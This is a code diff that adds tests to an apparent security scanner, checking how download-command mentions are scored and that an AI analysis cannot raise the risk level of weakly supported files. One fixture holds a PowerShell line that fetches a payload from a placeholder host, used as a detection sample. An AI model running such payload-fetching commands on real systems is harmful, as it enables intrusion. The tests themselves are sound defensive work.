@@ -19,6 +19,7 @@ from app.services.scanner.email_scanner import parse_eml_bytes
 from app.services.scanner.text_norm import redact_pii
 from app.services.memory import compute_feedback_discount
 from app.db import get_conn, log_audit, verify_audit_chain
+from app.services.incident_service import has_high_confidence_evidence
 from app.schemas import RuleSuggestion
 
 
@@ -49,6 +50,23 @@ def test_chinese_source_code_assignment_mentions_are_low_confidence():
     result = scan_file_bytes("report.py", assignment.encode("utf-8"))
     assert result.rule_score < 40
     assert not result.prompt_injection
+
+
+def test_download_command_mention_in_text_file_is_not_high_confidence():
+    result = scan_file_bytes(
+        "lecture-notes.txt",
+        b"Example only: use Invoke-WebRequest to download a file; this is a security class assignment.",
+    )
+    assert result.rule_score < 10
+    assert not has_high_confidence_evidence(result)
+
+
+def test_download_command_in_powershell_script_is_high_confidence():
+    result = scan_file_bytes(
+        "download.ps1",
+        b"Invoke-WebRequest http://example.invalid/payload",
+    )
+    assert has_high_confidence_evidence(result)
 
 
 def test_encoded_powershell_in_script_still_scores_high():
@@ -522,6 +540,39 @@ def test_policy_gate_prevents_llm_score_override():
     assert risk_level in ("high", "critical")
     assert injection is True
     assert suggested == "quarantine"
+
+
+def test_ai_cannot_promote_weak_file_signals_to_medium_or_high():
+    analysis = AIAnalysisResult(
+        risk_adjustment=30,
+        plain_summary="Potentially suspicious.",
+        potential_impact="Unclear.",
+        recommended_action="monitor",
+    )
+    low_score = apply_policy_gate(
+        rule_score=26,
+        rule_prompt_injection=False,
+        corroborated_high_confidence=False,
+        target_type="file",
+        analysis=analysis,
+    )
+    stacked_weak_signals = apply_policy_gate(
+        rule_score=66,
+        rule_prompt_injection=False,
+        corroborated_high_confidence=False,
+        target_type="file",
+        analysis=analysis,
+    )
+    confirmed_threat = apply_policy_gate(
+        rule_score=66,
+        rule_prompt_injection=False,
+        corroborated_high_confidence=True,
+        target_type="file",
+        analysis=analysis,
+    )
+    assert low_score[0] == 39 and low_score[1] == "low"
+    assert stacked_weak_signals[0] == 64 and stacked_weak_signals[1] == "medium"
+    assert confirmed_threat[0] == 96 and confirmed_threat[1] == "critical"
 
 
 def test_end_to_end_scan_quarantine_and_restore(monkeypatch, tmp_path):
